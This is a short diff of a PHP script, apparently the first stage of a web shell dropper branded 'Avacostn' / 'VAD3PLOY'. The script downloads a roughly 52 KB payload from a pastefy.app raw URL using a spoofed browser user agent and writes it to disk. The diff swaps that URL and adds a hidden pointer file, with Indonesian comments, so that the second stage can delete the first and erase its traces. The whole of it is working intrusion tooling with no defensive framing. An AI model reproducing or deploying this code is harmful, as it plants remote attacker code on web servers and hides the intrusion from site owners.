@@ -12,7 +12,7 @@ $m="VA"."D3PLOY";
 echo "<h1 style='color: red;'><strong>[ Avacostn ] - ";
 echo $m;
 
-$u="https://pastefy.app/rKaRQsM1/raw";
+$u="https://pastefy.app/roMEtebL/raw";
 $ua="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36";
 $min=20000;   // pastefy payload is ~52 KB; anything smaller is a CF error page
 
@@ -79,6 +79,13 @@ if($w===false){
   exit;
 }
 @chmod($p,0644);
+
+// --- pointer ke file ini: stage2 menghapus stage1 tanpa perlu menebak nama ---
+$ptr=$dir."/.s1_".substr(md5($dir),0,8).".p";
+$pv=@realpath($p); if($pv===false){$pv=$p;}
+$pw=@file_put_contents($ptr,$pv."\n".$name);
+@chmod($ptr,0600);
+echo "\n[STAGE1]pointer=".($pw===false?"gagal":basename($ptr))." target=".$pv;
 
 $size=@filesize($p);
 echo "\n[STAGE1]file=".$name;
